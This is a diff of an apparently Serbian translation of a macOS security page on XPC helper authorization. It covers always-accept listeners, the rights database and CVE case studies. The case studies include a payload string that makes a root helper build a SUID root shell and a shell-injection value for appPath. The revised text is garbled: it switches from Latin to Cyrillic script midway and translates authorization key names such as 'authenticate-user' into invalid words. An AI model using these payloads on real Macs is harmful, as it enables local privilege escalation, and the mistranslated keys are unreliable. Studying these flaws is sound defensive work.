@@ -1,101 +1,108 @@
-# macOS XPC autorizacija
+# <span class="translation-source-anchor" id="macos-xpc-authorization"></span>XPC autorizacija u macOS-u
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## XPC autorizacija
+## <span class="translation-source-anchor" id="xpc-authorization"></span>XPC autorizacija
 
-Apple takođe pruža drugi način za proveru da li povezani proces ima **dozvolu da pozove izloženi XPC metod**.<sup>[[2]](#references)</sup>
+Apple takođe pruža drugi način da proveri da li povezani proces ima **dozvolu da pozove izloženu XPC metodu**.<sup>[[2]](#references)</sup>
 
-Kada aplikacija treba da **izvršava radnje kao privilegovani korisnik**, umesto pokretanja aplikacije kao privilegovanog korisnika, ona obično instalira HelperTool kao root korisnik, kao XPC servis koji aplikacija može da pozove radi izvršavanja tih radnji. Međutim, aplikacija koja poziva servis treba da ima dovoljnu autorizaciju.
+Kada aplikacija treba da **izvršava radnje kao privilegovani korisnik**, umesto da pokreće aplikaciju kao privilegovani korisnik, obično instalira HelperTool kao XPC uslugu sa ovlašćenjima root korisnika, koju aplikacija može da pozove da bi izvršila te radnje. Međutim, aplikacija koja poziva uslugu treba da ima odgovarajuća ovlašćenja.
 
-### ShouldAcceptNewConnection uvek YES
+### <span class="translation-source-anchor" id="shouldacceptnewconnection-always-yes"></span>ShouldAcceptNewConnection uvek vraća YES
 
-Primer se može pronaći u [EvenBetterAuthorizationSample](https://github.com/brenwell/EvenBetterAuthorizationSample). U `App/AppDelegate.m` pokušava da se **poveže** sa **HelperTool**. A u `HelperTool/HelperTool.m`, funkcija **`shouldAcceptNewConnection`** **neće proveriti** nijedan od prethodno navedenih zahteva. Uvek će vratiti YES:<sup>[[1]](#references)</sup>
+Primer možete pronaći u projektu [EvenBetterAuthorizationSample](https://github.com/brenwell/EvenBetterAuthorizationSample). U datoteci `App/AppDelegate.m` pokušava da se **poveže** sa **HelperTool**. A u datoteci `HelperTool/HelperTool.m` funkcija **`shouldAcceptNewConnection`** **ne proverava** nijedan od prethodno navedenih uslova. Uvek vraća YES:<sup>[[1]](#references)</sup>
+
 ```objectivec
 - (BOOL)listener:(NSXPCListener *)listener shouldAcceptNewConnection:(NSXPCConnection *)newConnection
-// Called by our XPC listener when a new connection comes in.  We configure the connection
-// with our protocol and ourselves as the main object.
+    // Called by our XPC listener when a new connection comes in.  We configure the connection
+    // with our protocol and ourselves as the main object.
 {
-assert(listener == self.listener);
-#pragma unused(listener)
-assert(newConnection != nil);
+    assert(listener == self.listener);
+    #pragma unused(listener)
+    assert(newConnection != nil);
 
-newConnection.exportedInterface = [NSXPCInterface interfaceWithProtocol:@protocol(HelperToolProtocol)];
-newConnection.exportedObject = self;
-[newConnection resume];
+    newConnection.exportedInterface = [NSXPCInterface interfaceWithProtocol:@protocol(HelperToolProtocol)];
+    newConnection.exportedObject = self;
+    [newConnection resume];
 
-return YES;
+    return YES;
 }
 ```
-Za više informacija o pravilnom konfigurisanja ove provere:
+
+Više informacija o pravilnom podešavanju ove provere:
 
 
 {{#ref}}
 macos-xpc-connecting-process-check/
 {{#endref}}
 
-### Prava aplikacije
+### <span class="translation-source-anchor" id="application-rights"></span>Prava aplikacije
 
-Međutim, **autorizacija se obavlja kada se pozove metoda iz HelperTool-a**.
+Međutim, **prilikom pozivanja metode u okviru HelperTool-a ipak se obavlja određena autorizacija**.
 
-Funkcija **`applicationDidFinishLaunching`** iz `App/AppDelegate.m` kreira praznu authorization referencu nakon pokretanja aplikacije. Ovo bi uvek trebalo da funkcioniše.\
-Zatim će pokušati da **doda neka prava** toj authorization referenci pozivanjem funkcije `setupAuthorizationRights`:
+Funkcija **`applicationDidFinishLaunching`** iz datoteke `App/AppDelegate.m` kreira praznu referencu autorizacije nakon pokretanja aplikacije. To bi uvek trebalo da uspe.\
+Zatim će pokušati da **doda neka prava** toj referenci autorizacije pozivom funkcije `setupAuthorizationRights`:
+
 ```objectivec
 - (void)applicationDidFinishLaunching:(NSNotification *)note
 {
-[...]
-err = AuthorizationCreate(NULL, NULL, 0, &self->_authRef);
-if (err == errAuthorizationSuccess) {
-err = AuthorizationMakeExternalForm(self->_authRef, &extForm);
-}
-if (err == errAuthorizationSuccess) {
-self.authorization = [[NSData alloc] initWithBytes:&extForm length:sizeof(extForm)];
-}
-assert(err == errAuthorizationSuccess);
+    [...]
+    err = AuthorizationCreate(NULL, NULL, 0, &self->_authRef);
+    if (err == errAuthorizationSuccess) {
+        err = AuthorizationMakeExternalForm(self->_authRef, &extForm);
+    }
+    if (err == errAuthorizationSuccess) {
+        self.authorization = [[NSData alloc] initWithBytes:&extForm length:sizeof(extForm)];
+    }
+    assert(err == errAuthorizationSuccess);
 
-// If we successfully connected to Authorization Services, add definitions for our default
-// rights (unless they're already in the database).
+    // If we successfully connected to Authorization Services, add definitions for our default
+    // rights (unless they're already in the database).
 
-if (self->_authRef) {
-[Common setupAuthorizationRights:self->_authRef];
-}
+    if (self->_authRef) {
+        [Common setupAuthorizationRights:self->_authRef];
+    }
 
-[self.window makeKeyAndOrderFront:self];
+    [self.window makeKeyAndOrderFront:self];
 }
 ```
-Funkcija `setupAuthorizationRights` iz `Common/Common.m` će sačuvati prava aplikacije u auth bazi `/var/db/auth.db`. Obratite pažnju na to da će dodati samo prava koja još nisu u bazi:
+
+Funkcija `setupAuthorizationRights` iz datoteke `Common/Common.m` čuva prava aplikacije u bazi podataka autorizacije `/var/db/auth.db`. Obratite pažnju na to da dodaje samo prava koja još nisu u bazi podataka:
+
 ```objectivec
 + (void)setupAuthorizationRights:(AuthorizationRef)authRef
-// See comment in header.
+    // See comment in header.
 {
-assert(authRef != NULL);
-[Common enumerateRightsUsingBlock:^(NSString * authRightName, id authRightDefault, NSString * authRightDesc) {
-OSStatus    blockErr;
+    assert(authRef != NULL);
+    [Common enumerateRightsUsingBlock:^(NSString * authRightName, id authRightDefault, NSString * authRightDesc) {
+        OSStatus    blockErr;
 
-// First get the right.  If we get back errAuthorizationDenied that means there's
-// no current definition, so we add our default one.
+        // First get the right.  If we get back errAuthorizationDenied that means there's
+        // no current definition, so we add our default one.
 
-blockErr = AuthorizationRightGet([authRightName UTF8String], NULL);
-if (blockErr == errAuthorizationDenied) {
-blockErr = AuthorizationRightSet(
-authRef,                                    // authRef
-[authRightName UTF8String],                 // rightName
-(__bridge CFTypeRef) authRightDefault,      // rightDefinition
-(__bridge CFStringRef) authRightDesc,       // descriptionKey
-NULL,                                       // bundle (NULL implies main bundle)
-CFSTR("Common")                             // localeTableName
-);
-assert(blockErr == errAuthorizationSuccess);
-} else {
-// A right already exists (err == noErr) or any other error occurs, we
-// assume that it has been set up in advance by the system administrator or
-// this is the second time we've run.  Either way, there's nothing more for
-// us to do.
-}
-}];
+        blockErr = AuthorizationRightGet([authRightName UTF8String], NULL);
+        if (blockErr == errAuthorizationDenied) {
+            blockErr = AuthorizationRightSet(
+                authRef,                                    // authRef
+                [authRightName UTF8String],                 // rightName
+                (__bridge CFTypeRef) authRightDefault,      // rightDefinition
+                (__bridge CFStringRef) authRightDesc,       // descriptionKey
+                NULL,                                       // bundle (NULL implies main bundle)
+                CFSTR("Common")                             // localeTableName
+            );
+            assert(blockErr == errAuthorizationSuccess);
+        } else {
+            // A right already exists (err == noErr) or any other error occurs, we
+            // assume that it has been set up in advance by the system administrator or
+            // this is the second time we've run.  Either way, there's nothing more for
+            // us to do.
+        }
+    }];
 }
 ```
-Funkcija `enumerateRightsUsingBlock` koristi se za dobavljanje dozvola aplikacija, koje su definisane u `commandInfo`:
+
+Funkcija `enumerateRightsUsingBlock` služi za dobijanje dozvola aplikacija, koje su definisane u `commandInfo`:
+
 ```objectivec
 static NSString * kCommandKeyAuthRightName    = @"authRightName";
 static NSString * kCommandKeyAuthRightDefault = @"authRightDefault";
@@ -103,163 +110,171 @@ static NSString * kCommandKeyAuthRightDesc    = @"authRightDescription";
 
 + (NSDictionary *)commandInfo
 {
-static dispatch_once_t sOnceToken;
-static NSDictionary *  sCommandInfo;
+    static dispatch_once_t sOnceToken;
+    static NSDictionary *  sCommandInfo;
 
-dispatch_once(&sOnceToken, ^{
-sCommandInfo = @{
-NSStringFromSelector(@selector(readLicenseKeyAuthorization:withReply:)) : @{
-kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.readLicenseKey",
-kCommandKeyAuthRightDefault : @kAuthorizationRuleClassAllow,
-kCommandKeyAuthRightDesc    : NSLocalizedString(
-@"EBAS is trying to read its license key.",
-@"prompt shown when user is required to authorize to read the license key"
-)
-},
-NSStringFromSelector(@selector(writeLicenseKey:authorization:withReply:)) : @{
-kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.writeLicenseKey",
-kCommandKeyAuthRightDefault : @kAuthorizationRuleAuthenticateAsAdmin,
-kCommandKeyAuthRightDesc    : NSLocalizedString(
-@"EBAS is trying to write its license key.",
-@"prompt shown when user is required to authorize to write the license key"
-)
-},
-NSStringFromSelector(@selector(bindToLowNumberPortAuthorization:withReply:)) : @{
-kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.startWebService",
-kCommandKeyAuthRightDefault : @kAuthorizationRuleClassAllow,
-kCommandKeyAuthRightDesc    : NSLocalizedString(
-@"EBAS is trying to start its web service.",
-@"prompt shown when user is required to authorize to start the web service"
-)
-}
-};
-});
-return sCommandInfo;
+    dispatch_once(&sOnceToken, ^{
+        sCommandInfo = @{
+            NSStringFromSelector(@selector(readLicenseKeyAuthorization:withReply:)) : @{
+                kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.readLicenseKey",
+                kCommandKeyAuthRightDefault : @kAuthorizationRuleClassAllow,
+                kCommandKeyAuthRightDesc    : NSLocalizedString(
+                    @"EBAS is trying to read its license key.",
+                    @"prompt shown when user is required to authorize to read the license key"
+                )
+            },
+            NSStringFromSelector(@selector(writeLicenseKey:authorization:withReply:)) : @{
+                kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.writeLicenseKey",
+                kCommandKeyAuthRightDefault : @kAuthorizationRuleAuthenticateAsAdmin,
+                kCommandKeyAuthRightDesc    : NSLocalizedString(
+                    @"EBAS is trying to write its license key.",
+                    @"prompt shown when user is required to authorize to write the license key"
+                )
+            },
+            NSStringFromSelector(@selector(bindToLowNumberPortAuthorization:withReply:)) : @{
+                kCommandKeyAuthRightName    : @"com.example.apple-samplecode.EBAS.startWebService",
+                kCommandKeyAuthRightDefault : @kAuthorizationRuleClassAllow,
+                kCommandKeyAuthRightDesc    : NSLocalizedString(
+                    @"EBAS is trying to start its web service.",
+                    @"prompt shown when user is required to authorize to start the web service"
+                )
+            }
+        };
+    });
+    return sCommandInfo;
 }
 
 + (NSString *)authorizationRightForCommand:(SEL)command
-// See comment in header.
+    // See comment in header.
 {
-return [self commandInfo][NSStringFromSelector(command)][kCommandKeyAuthRightName];
+    return [self commandInfo][NSStringFromSelector(command)][kCommandKeyAuthRightName];
 }
 
 + (void)enumerateRightsUsingBlock:(void (^)(NSString * authRightName, id authRightDefault, NSString * authRightDesc))block
-// Calls the supplied block with information about each known authorization right..
+    // Calls the supplied block with information about each known authorization right..
 {
-[self.commandInfo enumerateKeysAndObjectsUsingBlock:^(id key, id obj, BOOL *stop) {
-#pragma unused(key)
-#pragma unused(stop)
-NSDictionary *  commandDict;
-NSString *      authRightName;
-id              authRightDefault;
-NSString *      authRightDesc;
+    [self.commandInfo enumerateKeysAndObjectsUsingBlock:^(id key, id obj, BOOL *stop) {
+        #pragma unused(key)
+        #pragma unused(stop)
+        NSDictionary *  commandDict;
+        NSString *      authRightName;
+        id              authRightDefault;
+        NSString *      authRightDesc;
 
-// If any of the following asserts fire it's likely that you've got a bug
-// in sCommandInfo.
+        // If any of the following asserts fire it's likely that you've got a bug
+        // in sCommandInfo.
 
-commandDict = (NSDictionary *) obj;
-assert([commandDict isKindOfClass:[NSDictionary class]]);
+        commandDict = (NSDictionary *) obj;
+        assert([commandDict isKindOfClass:[NSDictionary class]]);
 
-authRightName = [commandDict objectForKey:kCommandKeyAuthRightName];
-assert([authRightName isKindOfClass:[NSString class]]);
+        authRightName = [commandDict objectForKey:kCommandKeyAuthRightName];
+        assert([authRightName isKindOfClass:[NSString class]]);
 
-authRightDefault = [commandDict objectForKey:kCommandKeyAuthRightDefault];
-assert(authRightDefault != nil);
+        authRightDefault = [commandDict objectForKey:kCommandKeyAuthRightDefault];
+        assert(authRightDefault != nil);
 
-authRightDesc = [commandDict objectForKey:kCommandKeyAuthRightDesc];
-assert([authRightDesc isKindOfClass:[NSString class]]);
+        authRightDesc = [commandDict objectForKey:kCommandKeyAuthRightDesc];
+        assert([authRightDesc isKindOfClass:[NSString class]]);
 
-block(authRightName, authRightDefault, authRightDesc);
-}];
+        block(authRightName, authRightDefault, authRightDesc);
+    }];
 }
 ```
-To znači da će na kraju ovog procesa dozvole deklarisane unutar `commandInfo` biti sačuvane u `/var/db/auth.db`. Za **svaki metod** koji će **zahtevati autentikaciju**, baza sadrži **naziv dozvole** i **`kCommandKeyAuthRightDefault`**. Ovo drugo **označava ko može dobiti ovo pravo**.<sup>[[1]](#references)</sup>
 
-Postoje različiti opsezi kojima se označava ko može pristupiti određenom pravu. Neki od njih su definisani u [AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h) (možete [sve pronaći ovde](https://www.dssw.co.uk/reference/authorization-rights/)), ali ukratko:<sup>[[9]](#references)[[10]](#references)</sup>
+To znači da će se na kraju ovog postupka dozvole navedene u okviru `commandInfo` sačuvati u `/var/db/auth.db`. Za **svaku metodu** koja **zahteva autentifikaciju**, baza podataka sadrži **naziv dozvole** i **`kCommandKeyAuthRightDefault`**. Ovo poslednje **određuje ko može da dobije ovo pravo**.<sup>[[1]](#references)</sup>
 
-<table><thead><tr><th width="284.3333333333333">Naziv</th><th width="165">Vrednost</th><th>Opis</th></tr></thead><tbody><tr><td>kAuthorizationRuleClassAllow</td><td>allow</td><td>Bilo ko</td></tr><tr><td>kAuthorizationRuleClassDeny</td><td>deny</td><td>Niko</td></tr><tr><td>kAuthorizationRuleIsAdmin</td><td>is-admin</td><td>Trenutni korisnik mora biti administrator (u admin grupi)</td></tr><tr><td>kAuthorizationRuleAuthenticateAsSessionUser</td><td>authenticate-session-owner</td><td>Zatraži od korisnika da se autentifikuje.</td></tr><tr><td>kAuthorizationRuleAuthenticateAsAdmin</td><td>authenticate-admin</td><td>Zatraži od korisnika da se autentifikuje. Mora biti administrator (u admin grupi)</td></tr><tr><td>kAuthorizationRightRule</td><td>rule</td><td>Navedi pravila</td></tr><tr><td>kAuthorizationComment</td><td>comment</td><td>Navedi dodatne komentare o pravu</td></tr></tbody></table>
+Postoje različiti opsezi kojima se određuje ko može da pristupi nekom pravu. Neki od njih su definisani u datoteci [AuthorizationDB.h](https://github.com/aosm/Security/blob/master/Security/libsecurity_authorization/lib/AuthorizationDB.h) (sve ih možete pronaći [ovde](https://www.dssw.co.uk/reference/authorization-rights/)), ali ukratko:<sup>[[9]](#references)[[10]](#references)</sup>
 
-### Provera prava
+<table><thead><tr><th width="284.3333333333333">Name</th><th width="165">Value</th><th>Description</th></tr></thead><tbody><tr><td><code>kAuthorizationRuleClassAllow</code></td><td><code>allow</code></td><td>Anyone</td></tr><tr><td><code>kAuthorizationRuleClassDeny</code></td><td><code>deny</code></td><td>Nobody</td></tr><tr><td><code>kAuthorizationRuleIsAdmin</code></td><td><code>is-admin</code></td><td>Current user needs to be an admin (inside admin group)</td></tr><tr><td><code>kAuthorizationRuleAuthenticateAsSessionUser</code></td><td><code>authenticate-session-owner</code></td><td>Ask user to authenticate.</td></tr><tr><td><code>kAuthorizationRuleAuthenticateAsAdmin</code></td><td><code>authenticate-admin</code></td><td>Ask user to authenticate. He needs to be an admin (inside admin group)</td></tr><tr><td><code>kAuthorizationRightRule</code></td><td><code>rule</code></td><td>Specify rules</td></tr><tr><td><code>kAuthorizationComment</code></td><td><code>comment</code></td><td>Specify some extra comments on the right</td></tr></tbody></table>
 
-U `HelperTool/HelperTool.m`, funkcija **`readLicenseKeyAuthorization`** proverava da li je pozivalac ovlašćen da **izvrši ovaj metod** pozivanjem funkcije **`checkAuthorization`**. Ova funkcija proverava da li **`authData`** koje je poslao proces koji poziva ima **ispravan format**, a zatim proverava **šta je potrebno da bi se dobilo pravo** za pozivanje konkretnog metoda. Ako je sve u redu, **vraćeni `error` će biti `nil`**:
+### <span class="translation-source-anchor" id="rights-verification"></span>Provera prava
+
+U datoteci `HelperTool/HelperTool.m` funkcija **`readLicenseKeyAuthorization`** proverava da li je pozivalac ovlašćen da **izvrši tu metodu** tako što poziva funkciju **`checkAuthorization`**. Ova funkcija proverava da li **authData** koju je poslao proces pozivalac ima **ispravan format** , a zatim proverava **šta je potrebno da bi se dobilo pravo** na pozivanje konkretne metode. Ako sve prođe kako treba, **vraćeni `error` biće `nil`**:
+
 ```objectivec
 - (NSError *)checkAuthorization:(NSData *)authData command:(SEL)command
 {
-[...]
+    [...]
 
-// First check that authData looks reasonable.
+    // First check that authData looks reasonable.
 
-error = nil;
-if ( (authData == nil) || ([authData length] != sizeof(AuthorizationExternalForm)) ) {
-error = [NSError errorWithDomain:NSOSStatusErrorDomain code:paramErr userInfo:nil];
-}
+    error = nil;
+    if ( (authData == nil) || ([authData length] != sizeof(AuthorizationExternalForm)) ) {
+        error = [NSError errorWithDomain:NSOSStatusErrorDomain code:paramErr userInfo:nil];
+    }
 
-// Create an authorization ref from that the external form data contained within.
+    // Create an authorization ref from that the external form data contained within.
 
-if (error == nil) {
-err = AuthorizationCreateFromExternalForm([authData bytes], &authRef);
+    if (error == nil) {
+        err = AuthorizationCreateFromExternalForm([authData bytes], &authRef);
 
-// Authorize the right associated with the command.
+        // Authorize the right associated with the command.
 
-if (err == errAuthorizationSuccess) {
-AuthorizationItem   oneRight = { NULL, 0, NULL, 0 };
-AuthorizationRights rights   = { 1, &oneRight };
+        if (err == errAuthorizationSuccess) {
+            AuthorizationItem   oneRight = { NULL, 0, NULL, 0 };
+            AuthorizationRights rights   = { 1, &oneRight };
 
-oneRight.name = [[Common authorizationRightForCommand:command] UTF8String];
-assert(oneRight.name != NULL);
+            oneRight.name = [[Common authorizationRightForCommand:command] UTF8String];
+            assert(oneRight.name != NULL);
 
-err = AuthorizationCopyRights(
-authRef,
-&rights,
-NULL,
-kAuthorizationFlagExtendRights | kAuthorizationFlagInteractionAllowed,
-NULL
-);
-}
-if (err != errAuthorizationSuccess) {
-error = [NSError errorWithDomain:NSOSStatusErrorDomain code:err userInfo:nil];
-}
-}
+            err = AuthorizationCopyRights(
+                authRef,
+                &rights,
+                NULL,
+                kAuthorizationFlagExtendRights | kAuthorizationFlagInteractionAllowed,
+                NULL
+            );
+        }
+        if (err != errAuthorizationSuccess) {
+            error = [NSError errorWithDomain:NSOSStatusErrorDomain code:err userInfo:nil];
+        }
+    }
 
-if (authRef != NULL) {
-junk = AuthorizationFree(authRef, 0);
-assert(junk == errAuthorizationSuccess);
-}
+    if (authRef != NULL) {
+        junk = AuthorizationFree(authRef, 0);
+        assert(junk == errAuthorizationSuccess);
+    }
 
-return error;
+    return error;
 }
 ```
-Da bi **proverio zahteve za dobijanje prava** da pozove tu metodu, `authorizationRightForCommand` proverava prethodno pomenuti objekat **`commandInfo`**. Zatim poziva **`AuthorizationCopyRights`** da proveri **da li pozivalac ima prava** da pozove funkciju (imajte na umu da zastavice omogućavaju interakciju sa korisnikom).<sup>[[1]](#references)[[3]](#references)</sup>
 
-U ovom slučaju, za pozivanje funkcije `readLicenseKeyAuthorization`, `kCommandKeyAuthRightDefault` je definisan kao `@kAuthorizationRuleClassAllow`. Dakle, **svako može da je pozove**.
+Da bi **proverio uslove za dobijanje prava** za pozivanje te metode, `authorizationRightForCommand` proverava prethodno pomenuti objekat **`commandInfo`** . Zatim poziva **`AuthorizationCopyRights`** da proveri **da li pozivalac ima prava** da pozove funkciju (imajte u vidu da zastavice omogućavaju interakciju sa korisnikom).<sup>[[1]](#references)[[3]](#references)</sup>
 
-### Informacije o bazi podataka
+U ovom slučaju, za pozivanje funkcije `readLicenseKeyAuthorization`, `kCommandKeyAuthRightDefault` je definisano kao `@kAuthorizationRuleClassAllow`. Dakle, **svako može da je pozove**.
 
-Pomenuto je da se ove informacije čuvaju u `/var/db/auth.db`. Sva sačuvana pravila možete izlistati pomoću:
+### <span class="translation-source-anchor" id="db-information"></span>Informacije o bazi podataka
+
+Pomenuto je da se ove informacije čuvaju u `/var/db/auth.db`. Sva sačuvana pravila možete da izlistate pomoću:
+
 ```sql
 sudo sqlite3 /var/db/auth.db
 SELECT name FROM rules;
 SELECT name FROM rules WHERE name LIKE '%safari%';
 ```
-Zatim možete pročitati ko može da pristupi ovom pravu pomoću:
+
+Zatim možete da proverite ko može da pristupi tom pravu pomoću:
+
 ```bash
 security authorizationdb read com.apple.safaridriver.allow
 ```
-### Permissive rights
 
-Možete pronaći **sve konfiguracije dozvola** [**ovde**](https://www.dssw.co.uk/reference/authorization-rights/), ali kombinacije koje neće zahtevati interakciju korisnika bile bi:<sup>[[10]](#references)</sup>
+### <span class="translation-source-anchor" id="permissive-rights"></span>Previše permisivna prava
 
-1. **'authenticate-user': 'false'**
-- Ovo je najdirektniji ključ. Ako je podešen na `false`, navodi da korisnik ne mora da pruži autentikaciju da bi dobio ovo pravo.
-- Koristi se **u kombinaciji sa jednom od 2 opcije u nastavku ili uz navođenje grupe** kojoj korisnik mora pripadati.
-2. **'allow-root': 'true'**
-- Ako korisnik radi kao root korisnik (koji ima povišene dozvole), a ovaj ključ je podešen na `true`, root korisnik bi potencijalno mogao da dobije ovo pravo bez dodatne autentikacije. Međutim, dostizanje statusa root korisnika obično već zahteva autentikaciju, tako da ovo za većinu korisnika nije scenario „bez autentikacije“.
-3. **'session-owner': 'true'**
-- Ako je podešen na `true`, vlasnik sesije (trenutno prijavljeni korisnik) automatski bi dobio ovo pravo. Ovo može zaobići dodatnu autentikaciju ako je korisnik već prijavljen.
+**Sve konfiguracije dozvola** možete pronaći [**ovde**](https://www.dssw.co.uk/reference/authorization-rights/), ali kombinacije koje ne zahtevaju interakciju korisnika su:<sup>[[10]](#references)</sup>
+
+1. **'аутентификуј-корисника': 'нетачно'**
+   - Ovo je najdirektniji ključ. Ako je podešen na `false`, to znači da korisnik ne mora da se autentifikuje da bi dobio ovo pravo.
+   - Koristi se **u kombinaciji s jednim od dva ključa ispod ili uz navođenje grupe** kojoj korisnik mora da pripada.
+2. **'allow-root': 'тачно'**
+   - Ako korisnik radi kao root korisnik (koji ima povišene dozvole), a ovaj ključ je podešen na `true`, root korisnik bi potencijalno mogao da dobije ovo pravo bez dodatne autentifikacije. Međutim, prelazak na status root korisnika obično već zahteva autentifikaciju, pa za većinu korisnika ovo nije scenario „bez autentifikacije“.
+3. **'vlasnik-sesije': 'tačno'**
+   - Ako je podešen na `true`, vlasnik sesije (trenutno prijavljeni korisnik) automatski bi dobio ovo pravo. Time se može zaobići dodatna autentifikacija ako je korisnik već prijavljen.
 4. **'shared': 'true'**
-- Ovaj ključ ne dodeljuje prava bez autentikacije. Umesto toga, ako je podešen na `true`, to znači da se, nakon što je pravo autentikovano, ono može deliti između više procesa, bez potrebe da se svaki od njih ponovo autentikuje. Međutim, početno dodeljivanje prava i dalje bi zahtevalo autentikaciju, osim ako se ne kombinuje sa drugim ključevima kao što je `'authenticate-user': 'false'`.
+   - Ovaj ključ ne dodeljuje prava bez autentifikacije. Umesto toga, ako je podešen na `true`, to znači da nakon autentifikacije prava može da se deli između više procesa, bez potrebe da se svaki od njih ponovo autentifikuje. Međutim, početno dodeljivanje prava i dalje bi zahtevalo autentifikaciju, osim ako se ne kombinuje s drugim ključevima, kao što je `'authenticate-user': 'false'`.
 
-Možete [**koristiti ovu skriptu**](https://gist.github.com/carlospolop/96ecb9e385a4667b9e40b24e878652f9) da biste dobili interesantna prava:
+Možete [**da upotrebite ovu skriptu**](https://gist.github.com/carlospolop/96ecb9e385a4667b9e40b24e878652f9) da biste pronašli zanimljiva prava:
+
 ```bash
 Rights with 'authenticate-user': 'false':
 is-admin (admin), is-admin-nonshared (admin), is-appstore (_appstore), is-developer (_developer), is-lpadmin (_lpadmin), is-root (run as root), is-session-owner (session owner), is-webdeveloper (_webdeveloper), system-identity-write-self (session owner), system-install-iap-software (run as root), system-install-software-iap (run as root)
@@ -270,48 +285,54 @@ com-apple-aosnotification-findmymac-remove, com-apple-diskmanagement-reservekek,
 Rights with 'session-owner': 'true':
 authenticate-session-owner, authenticate-session-owner-or-admin, authenticate-session-user, com-apple-safari-allow-apple-events-to-run-javascript, com-apple-safari-allow-javascript-in-smart-search-field, com-apple-safari-allow-unsigned-app-extensions, com-apple-safari-install-ephemeral-extensions, com-apple-safari-show-credit-card-numbers, com-apple-safari-show-passwords, com-apple-icloud-passwordreset, com-apple-icloud-passwordreset, is-session-owner, system-identity-write-self, use-login-window-ui
 ```
-### Studije slučajeva zaobilaženja autorizacije
 
-- **CVE-2025-65842 – Acustica Audio Aquarius HelperTool**: Privilegovani Mach servis `com.acustica.HelperTool` prihvata svaku konekciju, a njegova rutina `checkAuthorization:` poziva `AuthorizationCopyRights(NULL, …)`, tako da bilo koji blob od 32 bajta prolazi. `executeCommand:authorization:withReply:` zatim prosleđuje stringove odvojene zarezima, koje kontroliše napadač, funkciji `NSTask` sa privilegijama root korisnika, što omogućava payload-e kao što je:
+### <span class="translation-source-anchor" id="authorization-bypass-case-studies"></span>Studije slučaja zaobilaženja autorizacije
+
+- **CVE-2025-65842 – Acustica Audio Aquarius HelperTool**: Privilegovani Mach servis `com.acustica.HelperTool` prihvata svaku vezu, a njegova rutina `checkAuthorization:` poziva `AuthorizationCopyRights(NULL, …)`, pa prolazi bilo koji blob od 32 bajta. `executeCommand:authorization:withReply:` zatim prosleđuje nizove razdvojene zarezima, koje kontroliše napadač, u `NSTask` sa root privilegijama, što omogućava payload-e poput:
+
 ```bash
 "/bin/sh,-c,cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash"
 ```
-trivijalno kreirati SUID root shell. Detalji su u [ovom tekstu](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/).<sup>[[6]](#references)</sup>
-- **CVE-2025-55076 – Plugin Alliance InstallationHelper**: Listener uvek vraća YES, a isti NULL `AuthorizationCopyRights` obrazac pojavljuje se u `checkAuthorization:`. Metod `exchangeAppWithReply:` dvaput konkatenira napadačev unos u `system()` string, pa ubacivanje shell metakaraktera u `appPath` (npr. `"/Applications/Test.app";chmod 4755 /tmp/rootbash;`) omogućava izvršavanje koda sa root privilegijama putem Mach servisa `com.plugin-alliance.pa-installationhelper`. Više informacija [ovde](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/).<sup>[[7]](#references)</sup>
-- **CVE-2024-4395 – Jamf Compliance Editor helper**: Pokretanje audita kreira `/Library/LaunchDaemons/com.jamf.complianceeditor.helper.plist`, izlaže Mach servis `com.jamf.complianceeditor.helper` i eksportuje `-executeScriptAt:arguments:then:` bez provere `AuthorizationExternalForm` ili code signature pozivaoca. Trivijalan exploit pomoću `AuthorizationCreate` kreira praznu referencu, povezuje se koristeći `[[NSXPCConnection alloc] initWithMachServiceName:options:NSXPCConnectionPrivileged]` i poziva metod za izvršavanje proizvoljnih binarnih datoteka sa root privilegijama. Kompletne reversing beleške (zajedno sa PoC-om) nalaze se u [tekstu autora Mykola Grymalyuka](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html).<sup>[[4]](#references)</sup>
-- **CVE-2025-25251 – FortiClient Mac helper**: FortiClient Mac verzije 7.0.0–7.0.14, 7.2.0–7.2.8 i 7.4.0–7.4.2 prihvatale su posebno kreirane XPC poruke koje su stizale do privileged helper-a bez authorization gate-ova. Pošto je helper verovao sopstvenom privileged `AuthorizationRef`-u, svaki lokalni korisnik koji je mogao da šalje poruke servisu mogao je da ga navede da izvrši proizvoljne promene konfiguracije ili komande sa root privilegijama. Detalji se nalaze u [SentinelOne sažetku advisora](https://www.sentinelone.com/vulnerability-database/cve-2025-25251/).<sup>[[5]](#references)</sup>
 
-#### Saveti za brzu trijažu
+лако створити SUID љуску са правима root корисника. Детаљи су у [овом тексту](https://almightysec.com/helpertool-xpc-service-local-privilege-escalation/).<sup>[[6]](#references)</sup>
+- **CVE-2025-55076 – помоћни програм за инсталацију Plugin Alliance**: Слушалац увек враћа YES, а исти образац са NULL вредношћу у `AuthorizationCopyRights` појављује се и у `checkAuthorization:`. Метод `exchangeAppWithReply:` двапут надовезује унос нападача у ниску за `system()`, па убацивање метакарактерâ љуске у `appPath` (нпр. `"/Applications/Test.app";chmod 4755 /tmp/rootbash;`) омогућава извршавање кода са правима root корисника преко Mach услуге `com.plugin-alliance.pa-installationhelper`. Више информација [овде](https://almightysec.com/Plugin-Alliance-HelperTool-XPC-Service-Local-Privilege-Escalation/).<sup>[[7]](#references)</sup>
+- **CVE-2024-4395 – помоћни програм Jamf Compliance Editor**: Покретање ревизије поставља `/Library/LaunchDaemons/com.jamf.complianceeditor.helper.plist`, излаже Mach услугу `com.jamf.complianceeditor.helper`, и извози `-executeScriptAt:arguments:then:` без провере `AuthorizationExternalForm` позиваоца или његовог потписа кода. Једноставан експлоит креира празну референцу помоћу `AuthorizationCreate`, повезује се са `[[NSXPCConnection alloc] initWithMachServiceName:options:NSXPCConnectionPrivileged]` и позива метод за извршавање произвољних бинарних датотека са правима root корисника. Комплетне белешке о реверзном инжењерингу (и PoC) налазе се у [тексту Mykole Grymalyuk-а](https://khronokernel.com/macos/2024/05/01/CVE-2024-4395.html).<sup>[[4]](#references)</sup>
